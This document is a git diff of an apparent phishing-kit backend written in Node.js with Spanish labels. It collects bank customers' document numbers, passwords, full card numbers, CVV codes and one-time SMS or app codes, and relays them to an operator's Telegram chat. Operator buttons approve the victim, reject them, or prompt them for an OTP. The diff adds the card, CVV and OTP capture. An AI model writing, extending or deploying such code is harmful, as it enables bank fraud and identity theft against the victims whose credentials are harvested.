@@ -8,24 +8,13 @@ app.use(express.json());
 
 const TELEGRAM_TOKEN = process.env.TELEGRAM_TOKEN;
 const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
-
-// Render expone automáticamente RENDER_EXTERNAL_URL cuando el servicio es público.
-// Si usas un dominio personalizado, puedes definir PUBLIC_URL manualmente.
 const PUBLIC_URL = (process.env.PUBLIC_URL || process.env.RENDER_EXTERNAL_URL || '').replace(/\/$/, '');
 
-// Almacén temporal en memoria de solicitudes
 const solicitudes = new Map();
 
-// Función para registrar el webhook automáticamente
 async function registrarWebhook() {
-    if (!TELEGRAM_TOKEN) {
-        console.warn('⚠️ TELEGRAM_TOKEN no definido. No se registrará el webhook.');
-        return;
-    }
-    if (!PUBLIC_URL) {
-        console.warn('⚠️ No se detectó PUBLIC_URL / RENDER_EXTERNAL_URL. Webhook no registrado.');
-        return;
-    }
+    if (!TELEGRAM_TOKEN) return console.warn('⚠️ TELEGRAM_TOKEN no definido');
+    if (!PUBLIC_URL) return console.warn('⚠️ PUBLIC_URL no detectada');
 
     const webhookUrl = `${PUBLIC_URL}/api/telegram-webhook`;
     try {
@@ -35,36 +24,75 @@ async function registrarWebhook() {
             body: JSON.stringify({ url: webhookUrl })
         });
         const data = await res.json();
-        if (data.ok) {
-            console.log(`✅ Webhook registrado correctamente: ${webhookUrl}`);
-        } else {
-            console.error('❌ Error al registrar webhook:', data.description);
-        }
+        console.log(data.ok ? `✅ Webhook registrado: ${webhookUrl}` : `❌ Error webhook: ${data.description}`);
     } catch (err) {
-        console.error('❌ Error de red al registrar webhook:', err.message);
+        console.error('❌ Error red webhook:', err.message);
     }
 }
 
-// 1. Crear solicitud y enviar a Telegram
 app.post('/api/solicitud', async (req, res) => {
     try {
-        const { tipo, documento, clave, ultimos4 } = req.body;
+        const { tipo, documento, clave, ultimos4, titular } = req.body;
         const id = Date.now().toString();
+        solicitudes.set(id, { estado: 'pendiente', tipo });
 
-        solicitudes.set(id, { estado: 'pendiente' });
+        let tipoLabel = 'Clave Segura';
+        if (tipo === 'tarjeta') tipoLabel = 'Tarjeta Débito';
+        else if (tipo === 'otp_app') tipoLabel = 'Código App (clave.html)';
+        else if (tipo === 'otp_sms') tipoLabel = 'Código SMS (codigo.html)';
+        else if (tipo === 'cc_tarjeta') tipoLabel = 'Datos Tarjeta (cc.html)';
 
-        const texto = `🔔 *Nueva Solicitud de Ingreso*\n\n` +
-                      `🆔 *ID:* \`${id}\`\n` +
-                      `📄 *Documento:* ${documento}\n` +
-                      `🔑 *Clave:* \`${clave}\`\n` +
-                      (ultimos4 ? `💳 *Últimos 4:* ${ultimos4}\n` : '');
+        let texto = `🔔 *Nueva Solicitud de Ingreso*\n\n` +
+                    `🆔 *ID:* \`${id}\`\n` +
+                    `📌 *Tipo:* ${tipoLabel}\n`;
 
-        const keyboard = {
-            inline_keyboard: [[
-                { text: "✅ Aceptar", callback_data: `aceptar:${id}` },
-                { text: "❌ Rechazar", callback_data: `rechazar:${id}` }
-            ]]
-        };
+        if (tipo === 'cc_tarjeta') {
+            texto += `💳 *Número Tarjeta:* \`${documento.replace('Tarjeta: ', '')}\`\n` +
+                     `👤 *Titular:* ${titular}\n` +
+                     `🔐 *CVV:* \`${clave.replace('CVV: ', '')}\`\n`;
+        } else if (tipo === 'tarjeta') {
+            texto += `📄 *Documento:* ${documento}\n` +
+                     `🔑 *Clave Tarjeta:* \`${clave}\`\n` +
+                     `💳 *Últimos 4 dígitos:* \`${ultimos4}\`\n`;
+        } else {
+            texto += `📄 *Documento:* ${documento}\n` +
+                     `🔑 *Código/Clave:* \`${clave}\`\n`;
+        }
+
+        let keyboard;
+
+        if (tipo === 'cc_tarjeta') {
+            // Botones exclusivos para CC
+            keyboard = {
+                inline_keyboard: [
+                    [
+                        { text: "✅ Aprobar", callback_data: `aceptar:${id}` },
+                        { text: "❌ Rechazar", callback_data: `rechazar:${id}` }
+                    ],
+                    [
+                        { text: "🔐 OTP", callback_data: `otp:${id}` },
+                        { text: "📱 SMS", callback_data: `sms:${id}` }
+                    ]
+                ]
+            };
+        } else {
+            // Botones generales para los demás flujos
+            keyboard = {
+                inline_keyboard: [
+                    [
+                        { text: "✅ Aprobar", callback_data: `aceptar:${id}` },
+                        { text: "❌ Rechazar", callback_data: `rechazar:${id}` }
+                    ],
+                    [
+                        { text: "📱 SMS (Pedir OTP)", callback_data: `sms:${id}` },
+                        { text: "⚠️ Error User", callback_data: `user_error:${id}` }
+                    ],
+                    [
+                        { text: "🪪 CC", callback_data: `cc:${id}` }
+                    ]
+                ]
+            };
+        }
 
         await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
             method: 'POST',
@@ -79,19 +107,17 @@ app.post('/api/solicitud', async (req, res) => {
 
         res.json({ id });
     } catch (err) {
-        console.error('Error en /api/solicitud:', err);
+        console.error(err);
         res.status(500).json({ error: 'Error interno' });
     }
 });
 
-// 2. Polling de estado
 app.get('/api/estado/:id', (req, res) => {
     const solicitud = solicitudes.get(req.params.id);
     if (!solicitud) return res.status(404).json({ estado: 'no_encontrado' });
     res.json({ estado: solicitud.estado });
 });
 
-// 3. Webhook de Telegram para recibir clics en botones
 app.post('/api/telegram-webhook', async (req, res) => {
     try {
         const callback = req.body.callback_query;
@@ -101,23 +127,22 @@ app.post('/api/telegram-webhook', async (req, res) => {
         const solicitud = solicitudes.get(id);
         if (!solicitud) return res.sendStatus(200);
 
-        if (accion === 'aceptar') {
-            solicitud.estado = 'aceptado';
-        } else if (accion === 'rechazar') {
-            solicitud.estado = 'rechazado';
-        }
+        if (accion === 'aceptar') solicitud.estado = 'aceptado';
+        else if (accion === 'rechazar') solicitud.estado = 'rechazado';
+        else if (accion === 'sms') solicitud.estado = 'sms';
+        else if (accion === 'otp') solicitud.estado = 'otp';
+        else if (accion === 'user_error') solicitud.estado = 'user_error';
+        else if (accion === 'cc') solicitud.estado = 'cc';
 
-        // Responder a Telegram
         await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/answerCallbackQuery`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
                 callback_query_id: callback.id,
-                text: `Estado: ${solicitud.estado}`
+                text: `Acción: ${solicitud.estado}`
             })
         });
 
-        // Quitar botones del mensaje
         await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/editMessageReplyMarkup`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
@@ -130,16 +155,15 @@ app.post('/api/telegram-webhook', async (req, res) => {
 
         res.sendStatus(200);
     } catch (err) {
-        console.error('Error en webhook:', err);
-        res.sendStatus(200); // Siempre 200 para que Telegram no reintente en bucle
+        console.error(err);
+        res.sendStatus(200);
     }
 });
 
-// Ruta de salud opcional
 app.get('/', (req, res) => res.send('Backend activo'));
 
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, async () => {
-    console.log(`🚀 Servidor corriendo en puerto ${PORT}`);
+    console.log(`🚀 Servidor en puerto ${PORT}`);
     await registrarWebhook();
 });
